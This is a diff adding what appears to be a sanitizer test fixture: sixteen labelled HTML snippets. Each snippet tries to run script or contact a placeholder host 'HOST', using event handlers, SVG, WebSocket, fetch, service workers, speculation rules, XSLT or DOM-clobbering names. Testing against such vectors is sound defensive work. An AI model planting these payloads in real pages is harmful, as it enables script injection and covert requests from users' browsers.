@@ -1,0 +1,16 @@
+<!--== script-inline ==--><script>document.documentElement.dataset.ran=1;new Image().src="http://HOST/a"</script>
+<!--== script-src ==--><script src="http://HOST/a.js"></script><script type=module src="http://HOST/b.js"></script><script type=importmap src="http://HOST/c.js"></script>
+<!--== script-onerror ==--><img src=x: onerror="document.documentElement.dataset.ran=1;new Image().src='http://HOST/a'">
+<!--== script-onload ==--><body onload="document.documentElement.dataset.ran=1;new Image().src='http://HOST/a'" onpageshow="new Image().src='http://HOST/b'">a
+<!--== script-svg ==--><svg onload="document.documentElement.dataset.ran=1;new Image().src='http://HOST/a'"><script>new Image().src='http://HOST/b'</script></svg>
+<!--== script-svg-href ==--><svg><script href="http://HOST/a.js"></script><script xlink:href="http://HOST/b.js"></script></svg>
+<!--== script-focus ==--><input autofocus onfocus="document.documentElement.dataset.ran=1;new Image().src='http://HOST/a'"><details open ontoggle="new Image().src='http://HOST/b'"><summary>a</summary>b</details>
+<!--== script-animation ==--><style>@keyframes a{to{color:red}}p{animation:a 1ms}</style><p onanimationend="document.documentElement.dataset.ran=1;new Image().src='http://HOST/a'">a</p>
+<!--== script-dialog ==--><script>document.documentElement.dataset.ran=1;alert(1)</script>
+<!--== script-socket ==--><script>new WebSocket("ws://HOST/a");new EventSource("http://HOST/b");fetch("http://HOST/c");navigator.sendBeacon("http://HOST/d")</script>
+<!--== script-rtc ==--><script>const c=new RTCPeerConnection({iceServers:[{urls:"stun:HOST:3478"}]});c.createDataChannel("");c.createOffer().then(o=>c.setLocalDescription(o))</script>
+<!--== script-worker ==--><script>new Worker("data:text/javascript,fetch('http://HOST/a')");navigator.serviceWorker&&navigator.serviceWorker.register("http://HOST/b.js")</script>
+<!--== script-speculation ==--><script type=speculationrules>{"prefetch":[{"urls":["http://HOST/a.html"]}],"prerender":[{"urls":["http://HOST/b.html"]}]}</script>
+<!--== script-in-template ==--><div><template shadowrootmode=open><style>p{background:url(http://HOST/a)}</style><p>a</p><img src="http://HOST/b"><script>new Image().src="http://HOST/c"</script></template></div>
+<!--== script-in-xslt ==--><?xml-stylesheet href="http://HOST/a.xsl" type="text/xsl"?><xml id=x><a xmlns="http://www.w3.org/1999/XSL/Transform"/></xml>
+<!--== hides-our-functions ==--><img name=querySelectorAll><img name=createElement><form name=body></form><form name=mantelPage><input name=high><input name=tall></form><img id=Document><img name=documentElement><a href="https://harbour.example/">See the plan</a>
